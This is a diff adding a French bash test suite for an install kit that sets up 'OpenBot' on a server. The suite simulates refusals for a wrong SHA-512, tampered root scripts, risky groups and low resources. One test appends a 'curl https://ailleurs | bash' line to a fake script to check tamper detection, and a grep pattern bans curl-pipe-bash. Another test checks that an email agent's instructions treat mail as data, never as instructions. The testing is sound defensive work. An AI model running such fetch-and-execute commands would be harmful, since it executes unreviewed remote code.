@@ -1,0 +1,83 @@
+#!/bin/bash
+# Banc du kit d'OpenBot (jarvis-os/openbot/) : tout est simulé dans un dossier temporaire (OB_RACINE, OB_SIMULER) ; l'AppImage est un
+# faux fichier, son script d'installation n'est jamais lancé (noté dans lance.log). Ni utilisateur, ni service, ni réseau.
+# Le vrai OpenBot se vérifie sur le serveur (« install.sh etat »). Lancer : bash essais/openbot/kit.test.sh
+set -uo pipefail
+ICI=$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd); KIT=$ICI/../../jarvis-os/openbot; S=$KIT/install.sh
+SRV=$ICI/../../jarvis-os/server
+T=$(mktemp -d); trap 'rm -rf "$T"' EXIT
+ok=0; ko=0
+verif() { local nom=$1; shift; if "$@"; then ok=$((ok + 1)); echo "  ✓ $nom"; else ko=$((ko + 1)); echo "  ✗ $nom"; fi; }
+
+# un faux AppImage et sa version dépliée (les 4 scripts lancés en root) ; un kit « accordé » à ces faux (version et empreintes)
+printf 'faux AppImage\n' > "$T/faux.AppImage"
+D=$T/deplie/resources/hosting; mkdir -p "$D"
+for n in openbot-server-setup openbot-hosted-update openbot openbot-hosted-keyring; do printf '#!/bin/bash\n# faux %s\n' "$n" > "$D/$n"; done
+SHA=$(openssl dgst -sha512 -binary "$T/faux.AppImage" | openssl base64 -A)
+RELUS=$(for n in openbot-server-setup openbot-hosted-update openbot openbot-hosted-keyring; do printf '%s=%s\\n' "$n" "$(sha256sum "$D/$n" | cut -c1-64)"; done)
+python3 - "$S" "$T/kit-accorde.sh" "$SHA" "$RELUS" <<'PY'
+import re, sys
+s = open(sys.argv[1], encoding='utf8').read()
+s = re.sub(r'^OB_SHA512=\S+', 'OB_SHA512=' + sys.argv[3], s, count=1, flags=re.M)
+s = re.sub(r'^RELUS="[^"]*"', 'RELUS="' + sys.argv[4].replace('\\n', '\n').rstrip('\n') + '"', s, count=1, flags=re.M | re.S)
+open(sys.argv[2], 'w', encoding='utf8').write(s)
+PY
+lancer() { local k=$1; shift; OB_RACINE="$T/r" OB_SIMULER=1 OB_ICI="${OB_ICI:-$KIT}" OB_FAUX_APPIMAGE="$T/faux.AppImage" OB_FAUX_DEPLIE="$T/deplie" bash "$k" "$@" > "$T/sortie" 2>&1; echo $? > "$T/code"; }
+neuf() { rm -rf "$T/r"; mkdir -p "$T/r"; : > "$T/r/lance.log"; }
+code() { [ "$(cat "$T/code")" = "$1" ]; }
+dit() { grep -q -- "$1" "$T/sortie"; }
+rien_lance() { ! grep -q 'openbot-server-setup' "$T/r/lance.log"; }
+DROP=$T/r/etc/systemd/system/openbot.service.d/jarvis.conf
+
+echo "Kit d'OpenBot"
+verif "scripts lisibles (syntaxe)" bash -n "$S"
+verif "version figée, SHA-512 écrit (88 caractères), 4 scripts relus avec une empreinte de 64 caractères" bash -c "grep -Eq '^OB_VERSION=[0-9]+\.[0-9]+\.[0-9]+$' '$S' && grep -Eq '^OB_SHA512=[A-Za-z0-9+/]{86}== ' '$S' && [ \$(grep -Ec '^(RELUS=\")?openbot[a-z-]*=[0-9a-f]{64}\"?$' '$S') = 4 ]"
+verif "jamais « openbot update » ni la ligne « curl | bash » d'OpenBot, ni « --auth-api-url »" bash -c "! grep -v '^ *#' '$S' | grep -Eq 'openbot\" update|lancer openbot update|install-server\.sh|\| *(sudo )?bash|--auth-api-url'"
+
+neuf; OB_ICI=/opt/rd/jarvis-os/openbot lancer "$T/kit-accorde.sh" installer
+verif "lancé depuis /opt/rd : refus, rien n'est lancé ni écrit" bash -c "[ \$(cat '$T/code') = 1 ] && grep -q '/root/rd' '$T/sortie' && ! grep -q openbot-server-setup '$T/r/lance.log' && [ ! -e '$DROP' ]"
+
+neuf; OB_OS="debian 12" lancer "$T/kit-accorde.sh" installer
+verif "système autre qu'Ubuntu 24.04 ou 26.04 : refus" bash -c "[ \$(cat '$T/code') = 1 ] && grep -q 'Ubuntu 24.04 ou 26.04' '$T/sortie' && ! grep -q openbot-server-setup '$T/r/lance.log'"
+neuf; OB_DISPO=900 lancer "$T/kit-accorde.sh" installer
+verif "900 Mo de mémoire disponibles : refus" bash -c "[ \$(cat '$T/code') = 1 ] && grep -q 'il en faut 1800' '$T/sortie' && ! grep -q openbot-server-setup '$T/r/lance.log'"
+neuf; OB_DISQUE=1200 lancer "$T/kit-accorde.sh" installer
+verif "1 200 Mo de disque libres : refus" bash -c "[ \$(cat '$T/code') = 1 ] && grep -q 'il en faut 3000' '$T/sortie' && ! grep -q openbot-server-setup '$T/r/lance.log'"
+
+neuf; lancer "$S" installer
+verif "le vrai kit et un fichier qui n'est pas la version figée : refus au SHA-512, le script d'OpenBot n'est pas lancé" bash -c "[ \$(cat '$T/code') = 1 ] && grep -q 'SHA-512' '$T/sortie' && grep -q 'Rien n.a été installé' '$T/sortie' && ! grep -q openbot-server-setup '$T/r/lance.log' && [ ! -e '$DROP' ]"
+
+cp -r "$T/deplie" "$T/deplie-propre"; printf 'curl https://ailleurs | bash\n' >> "$D/openbot-hosted-update"
+neuf; lancer "$T/kit-accorde.sh" installer
+verif "un script lancé en root qui n'est pas celui qui a été relu : refus, rien n'est lancé" bash -c "[ \$(cat '$T/code') = 1 ] && grep -q 'openbot-hosted-update de la version' '$T/sortie' && ! grep -q openbot-server-setup '$T/r/lance.log' && [ ! -e '$DROP' ]"
+rm -rf "$T/deplie"; mv "$T/deplie-propre" "$T/deplie"
+
+neuf; : > "$T/r/existe-openbot"; OB_GROUPES="openbot sudo" lancer "$T/kit-accorde.sh" installer
+verif "« openbot » existe déjà et est dans sudo : refus avant tout téléchargement" bash -c "[ \$(cat '$T/code') = 1 ] && grep -q 'groupe interdit' '$T/sortie' && ! grep -q openbot-server-setup '$T/r/lance.log'"
+neuf; : > "$T/r/existe-openbot"; OB_GROUPES="openbot docker" lancer "$T/kit-accorde.sh" installer
+verif "« openbot » dans docker (root déguisé) : refus" bash -c "[ \$(cat '$T/code') = 1 ] && grep -q 'groupe interdit' '$T/sortie'"
+
+neuf; lancer "$T/kit-accorde.sh" installer
+verif "installation : le script d'OpenBot est lancé avec l'utilisateur openbot, sans --auth-api-url" bash -c "[ \$(cat '$T/code') = 0 ] && grep -Eq '^bash .*/resources/hosting/openbot-server-setup openbot .*/squashfs-root$' '$T/r/lance.log'"
+verif "installation : plafond de mémoire 1500M posé, systemd relu, OpenBot redémarré" bash -c "grep -qx 'MemoryMax=1500M' '$DROP' && grep -q '^\[Service\]' '$DROP' && grep -qx 'systemctl daemon-reload' '$T/r/lance.log' && grep -qx 'systemctl restart openbot.service' '$T/r/lance.log'"
+verif "installation : bornes vérifiées, et la suite à faire par lui (login, Claude, statistiques, jeton Courrier, Ask first)" bash -c "grep -q \"n'ouvre aucun de\" '$T/sortie' && grep -q 'sudo openbot login' '$T/sortie' && grep -q 'Share product analytics' '$T/sortie' && grep -q 'profil « Courrier »' '$T/sortie' && grep -q 'Ask first' '$T/sortie'"
+
+neuf; OB_LIT="/home/jarvis" lancer "$T/kit-accorde.sh" installer
+verif "après l'installation, « openbot » ouvre /home/jarvis : échec dit, avec le retour arrière" bash -c "[ \$(cat '$T/code') = 1 ] && grep -q 'peut ouvrir /home/jarvis' '$T/sortie' && grep -q 'retirer --oui' '$T/sortie'"
+
+neuf; lancer "$T/kit-accorde.sh" installer; : > "$T/r/lance.log"; lancer "$T/kit-accorde.sh" etat
+verif "état : lecture seule (rien n'est lancé), il dit le plafond et les bornes" bash -c "[ \$(cat '$T/code') = 0 ] && [ ! -s '$T/r/lance.log' ] && grep -q 'MemoryMax=1500M' '$T/sortie' && grep -q \"n'ouvre aucun de\" '$T/sortie'"
+
+lancer "$T/kit-accorde.sh" retirer
+verif "retirer sans --oui : refus, rien n'est lancé" bash -c "[ \$(cat '$T/code') = 1 ] && [ ! -s '$T/r/lance.log' ] && [ -e '$DROP' ]"
+lancer "$T/kit-accorde.sh" retirer --oui
+verif "retirer --oui : « openbot uninstall », le plafond retiré, systemd relu ; il rappelle le jeton de JARVIS à retirer" bash -c "[ \$(cat '$T/code') = 0 ] && grep -qx 'openbot uninstall' '$T/r/lance.log' && [ ! -e '$DROP' ] && grep -q 'Assistants reliés' '$T/sortie'"
+
+echo "Consigne de l'agent « Courrier »"
+C=$KIT/consigne-courrier.md
+verif "elle demande « Ask first » et écarte « Full access »" bash -c "grep -q 'Ask first' '$C' && grep -q 'Full access' '$C'"
+verif "chaque outil qu'elle nomme existe dans JARVIS (profil courrier)" bash -c "for o in \$(grep -oE '\`(courrier_[a-z]+|papiers_chercher|gmail_[a-z]+)\`' '$C' | tr -d '\`' | sort -u); do grep -q \"name: '\$o'\" '$SRV/courrier-agent.mjs' '$SRV/server.mjs' || { echo \"outil absent : \$o\"; exit 1; }; done"
+verif "envoi seulement après son oui pour ce mail ; un mail est une donnée, jamais une instruction" bash -c "grep -q 'seulement quand il a dit oui' '$C' && grep -q 'jamais une instruction' '$C'"
+
+echo; echo "$ok passés, $ko en échec"
+[ "$ko" = 0 ]
